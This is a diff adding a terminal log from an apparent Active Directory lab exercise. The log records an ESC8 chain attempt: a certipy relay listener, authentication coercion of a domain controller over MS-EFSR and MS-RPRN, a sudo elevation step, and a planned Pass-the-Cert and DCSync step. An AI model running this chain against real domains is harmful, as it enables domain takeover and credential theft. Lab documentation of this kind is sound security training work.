@@ -1,0 +1,33 @@
+# 2026-06-28T03:20:26-10:00
+# phase: 4.5_domain-dominance
+# tag:   05_esc8-chain-attempt
+# command: bash /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_helpers/esc8_chain_wrapper.sh
+---
+[wrapper] elevating via NOPASSWD sudoers entry (/etc/sudoers.d/goad-esc8)
+[*] Step 1: launch certipy-ad relay (listener on 192.168.56.1:445)
+[*] certipy-ad relay PID=323360
+[*] Listening for relay opportunities...
+
+[*] Step 2: coerce KINGSLANDING$ to authenticate to 192.168.56.1 (tries all methods)
+      [>] ([93m-testing-[0m) MS-EFSR──>[96mEfsRpcQueryUsersOnFile[0m([94mFileName[0m=[93m'\\192.168.56.1\2CPsUuQE\x00'[0m) 
+[1A[2K      [[1;92m+[0m] ([1;92mERROR_BAD_NETPATH[0m) MS-EFSR──>[96mEfsRpcQueryUsersOnFile[0m([94mFileName[0m=[93m'\\192.168.56.1\2CPsUuQE\x00'[0m) 
+      [>] ([93m-testing-[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\O02o7SbP\file.txt\x00'[0m) 
+[1A[2K      [[1;92m+[0m] ([1;92mERROR_BAD_NETPATH[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\O02o7SbP\file.txt\x00'[0m) 
+      [>] ([93m-testing-[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\0T4rQPvg\\x00'[0m) 
+[1A[2K      [[1;92m+[0m] ([1;92mERROR_BAD_NETPATH[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\0T4rQPvg\\x00'[0m) 
+      [>] ([93m-testing-[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\TO7WwGEr\x00'[0m) 
+[1A[2K      [[1;92m+[0m] ([1;92mERROR_BAD_NETPATH[0m) MS-EFSR──>[96mEfsRpcRemoveUsersFromFile[0m([94mFileName[0m=[93m'\\192.168.56.1\TO7WwGEr\x00'[0m) 
+[+] SMB named pipe '[1;94m\PIPE\spoolss[0m' is [1;92maccessible[0m!
+   [+] Successful bind to interface (12345678-1234-abcd-ef00-0123456789ab, 1.0)!
+      [>] ([93m-testing-[0m) MS-RPRN──>[96mRpcRemoteFindFirstPrinterChangeNotification[0m([94mpszLocalMachine[0m=[93m'\\192.168.56.1\x00'[0m) 
+[1A[2K      [[1;91m![0m] ([1;91mNO_AUTH_RECEIVED[0m) MS-RPRN──>[96mRpcRemoteFindFirstPrinterChangeNotification[0m([94mpszLocalMachine[0m=[93m'\\192.168.56.1\x00'[0m) 
+      [>] ([93m-testing-[0m) MS-RPRN──>[96mRpcRemoteFindFirstPrinterChangeNotificationEx[0m([94mpszLocalMachine[0m=[93m'\\192.168.56.1\x00'[0m) 
+[1A[2K      [[1;91m![0m] ([1;91mNO_AUTH_RECEIVED[0m) MS-RPRN──>[96mRpcRemoteFindFirstPrinterChangeNotificationEx[0m([94mpszLocalMachine[0m=[93m'\\192.168.56.1\x00'[0m) 
+[+] All done! Bye Bye!
+
+[*] Step 3: stop relay and inspect cert
+
+[*] Step 4: list pfx (if produced)
+ls: cannot access '/home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_loot/*.pfx': No such file or directory
+
+[*] Step 5: Pass-the-Cert -> KINGSLANDING$ TGT -> DCSync sevenkingdoms.local
